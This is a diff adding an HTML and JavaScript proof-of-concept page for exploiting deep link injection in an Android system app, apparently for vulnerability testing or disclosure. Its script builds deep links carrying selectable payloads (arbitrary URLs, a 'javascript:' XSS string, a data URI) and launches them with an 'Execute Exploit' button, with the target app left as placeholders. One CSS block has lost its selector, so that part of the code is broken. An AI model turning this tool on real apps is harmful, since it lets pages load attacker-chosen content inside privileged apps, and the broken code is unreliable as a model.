@@ -1,0 +1,314 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System App Deep Link Vulnerability PoC</title>
+    <style>
+        :root {
+            --danger: #d00000;
+            --success: #2d6a4f;
+            --warning: #ffb703;
+            --dark: #001d3d;
+            --light: #e0fbfc;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: var(--dark);
+            color: var(--light);
+            margin: 0;
+            padding: 20px;
+        }
+
+ min-width: 300px;
+            max-width: 600px;
+            margin: 40px auto;
+            background: #003566;
+            padding: 2rem;
+            border-radius: 12px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+            border: 2px solid var(--warning);
+        }
+
+        .warning {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 20px;
+            padding: 15px;
+            background: rgba(255, 183, 3, 0.1);
+            border-left: 4px solid var(--warning);
+            border-radius: 4px;
+        }
+
+        .warning-icon {
+            font-size: 24px;
+        }
+
+        h1 {
+            margin: 0 0 10px 0;
+            color: var(--warning);
+            font-size: 1.5rem;
+        }
+
+        h2 {
+            font-size: 1.2rem;
+            margin: 20px 0 10px 0;
+            color: #8ecae6;
+            border-bottom: 1px solid rgba(142, 202, 230, 0.3);
+            padding-bottom: 5px;
+        }
+
+        .vuln-info {
+            background: rgba(0, 0, 0, 0.3);
+            padding: 15px;
+            border-radius: 6px;
+            margin: 15px 0;
+            font-size: 0.9rem;
+        }
+
+        .info-row {
+            display: flex;
+            margin: 8px 0;
+        }
+
+        .label {
+            color: #8ecae6;
+            font-weight: 600;
+            min-width: 120px;
+        }
+
+        .payload-selector {
+            display: flex;
+            gap: 10px;
+            margin: 20px 0;
+            flex-wrap: wrap;
+        }
+
+        .payload-btn {
+            background: rgba(255, 255, 255, 0.1);
+            border: 1px solid rgba(255, 255, 255, 0.3);
+            color: var(--light);
+            padding: 8px 16px;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-size: 0.85rem;
+        }
+
+        .payload-btn:hover {
+            background: rgba(255, 255, 255, 0.2);
+        }
+
+        .payload-btn.active {
+            background: var(--warning);
+            border-color: var(--warning);
+            color: var(--dark);
+            font-weight: 600;
+        }
+
+        .url-display {
+            background: rgba(0, 0, 0, 0.4);
+            padding: 15px;
+            border-radius: 6px;
+            margin: 15px 0;
+            font-family: 'Courier New', monospace;
+            font-size: 0.85rem;
+            word-break: break-all;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .exploit-btn {
+            display: block;
+            width: 100%;
+            padding: 15px;
+            margin-top: 20px;
+            background: var(--danger);
+            color: white;
+            border: 2px solid var(--danger);
+            border-radius: 6px;
+            font-weight: bold;
+            font-size: 1.1rem;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .exploit-btn:hover {
+            background: transparent;
+            color: var(--danger);
+        }
+
+        .status {
+            margin-top: 15px;
+            padding: 10px;
+            border-radius: 4px;
+            font-size: 0.9rem;
+            display: none;
+        }
+
+        .status.pending {
+            background: rgba(255, 183, 3, 0.2);
+            border: 1px solid var(--warning);
+        }
+
+        .status.success {
+            background: rgba(45, 106, 79, 0.2);
+            border: 1px solid var(--success);
+            display: block;
+        }
+
+        .status.error {
+            background: rgba(208, 0, 0, 0.2);
+            border: 1px solid var(--danger);
+            display: block;
+        }
+
+        .log {
+            background: rgba(0, 0, 0, 0.5);
+            padding: 10px;
+            border-radius: 4px;
+            margin-top: 10px;
+            font-family: 'Courier New', monospace;
+            font-size: 0.8rem;
+            max-height: 150px;
+            overflow-y: auto;
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="warning">
+            <span class="warning-icon">⚠️</span>
+            <div>
+                <h1>System App Vulnerability Detected</h1>
+                <p style="margin: 0; opacity: 0.9;">Deep link injection allows arbitrary URL loading</p>
+            </div>
+        </div>
+
+        <div class="vuln-info">
+            <div class="info-row">
+                <span class="label">Package:</span>
+                <span>[PACKAGE_NAME]</span>
+            </div>
+            <div class="info-row">
+                <span class="label">Activity:</span>
+                <span>[ACTIVITY_NAME]</span>
+            </div>
+            <div class="info-row">
+                <span class="label">Parameter:</span>
+                <span>[PARAMETER_NAME]</span>
+            </div>
+        </div>
+
+        <h2>Select Payload</h2>
+        <div class="payload-selector" id="payloadSelector">
+            <button class="payload-btn active" data-payload="default">Google</button>
+            <button class="payload-btn" data-payload="baidu">Baidu</button>
+            <button class="payload-btn" data-payload="javascript">JavaScript</button>
+            <button class="payload-btn" data-payload="data-uri">Data URI</button>
+            <button class="payload-btn" data-payload="custom">Custom</button>
+        </div>
+
+        <div id="customInput" style="display: none; margin-top: 10px;">
+            <input type="text" id="customUrl" 
+                   placeholder="Enter custom URL" 
+                   style="width: 100%; padding: 10px; border-radius: 4px; border: 1px solid rgba(255,255,255,0.3); background: rgba(0,0,0,0.3); color: white;">
+        </div>
+
+        <h2>Generated Deep Link</h2>
+        <div class="url-display" id="urlDisplay">Click "Select Payload" to generate</div>
+
+        <button class="exploit-btn" id="exploitBtn">Execute Exploit</button>
+
+        <div class="status" id="status"></div>
+        <div class="log" id="log"></div>
+    </div>
+
+    <script>
+        const CONFIG = {
+            scheme: "[SCHEME_PLACEHOLDER]",
+            host: "[HOST_PLACEHOLDER]",
+            param: "[PARAM_PLACEHOLDER]"
+        };
+
+        const PAYLOADS = {
+            default: "https://www.google.com",
+            baidu: "https://www.baidu.com",
+            javascript: "javascript:alert('XSS')",
+            'data-uri': "data:text/html,<h1>Data URI Loaded</h1>",
+            custom: ""
+        };
+
+        let selectedPayload = "default";
+
+        function log(message, type = "info") {
+            const logDiv = document.getElementById('log');
+            const timestamp = new Date().toLocaleTimeString();
+            const color = type === "error" ? "#ff6b6b" : type === "success" ? "#6bff6b" : "#e0fbfc";
+            logDiv.innerHTML += `<div style="color: ${color};">[${timestamp}] ${message}</div>`;
+            logDiv.scrollTop = logDiv.scrollHeight;
+        }
+
+        function generateDeepLink() {
+            let payload = PAYLOADS[selectedPayload];
+            
+            if (selectedPayload === "custom") {
+                payload = document.getElementById('customUrl').value || "https://example.com";
+            }
+
+            const baseUrl = CONFIG.host ? `${CONFIG.scheme}://${CONFIG.host}` : `${CONFIG.scheme}://`;
+            const deepLink = `${baseUrl}?${CONFIG.param}=${encodeURIComponent(payload)}`;
+
+            document.getElementById('urlDisplay').textContent = deepLink;
+            document.getElementById('exploitBtn').onclick = () => executeExploit(deepLink);
+            
+            return deepLink;
+        }
+
+        function executeExploit(deepLink) {
+            log(`Executing deep link: ${deepLink.substring(0, 100)}...`);
+            
+            const statusDiv = document.getElementById('status');
+            statusDiv.className = 'status pending';
+            statusDiv.textContent = '⏳ Waiting for app response...';
+            statusDiv.style.display = 'block';
+
+            try {
+                window.location.href = deepLink;
+                
+                setTimeout(() => {
+                    log('Deep link triggered', 'success');
+                    statusDiv.className = 'status success';
+                    statusDiv.textContent = '✓ Exploit triggered successfully';
+                }, 1000);
+
+            } catch (error) {
+                log(`Error: ${error.message}`, 'error');
+                statusDiv.className = 'status error';
+                statusDiv.textContent = '✗ Failed to execute exploit';
+            }
+        }
+
+        document.querySelectorAll('.payload-btn').forEach(btn => {
+            btn.addEventListener('click', () => {
+                document.querySelectorAll('.payload-btn').forEach(b => b.classList.remove('active'));
+                btn.classList.add('active');
+                
+                selectedPayload = btn.dataset.payload;
+                document.getElementById('customInput').style.display = 
+                    selectedPayload === 'custom' ? 'block' : 'none';
+                
+                generateDeepLink();
+                log(`Selected payload: ${selectedPayload}`);
+            });
+        });
+
+        document.getElementById('customUrl')?.addEventListener('input', generateDeepLink);
+
+        log('PoC initialized');
+        log(`Target: ${CONFIG.scheme}://${CONFIG.host || ''}`);
+        generateDeepLink();
+    </script>
+</body>
+</html>
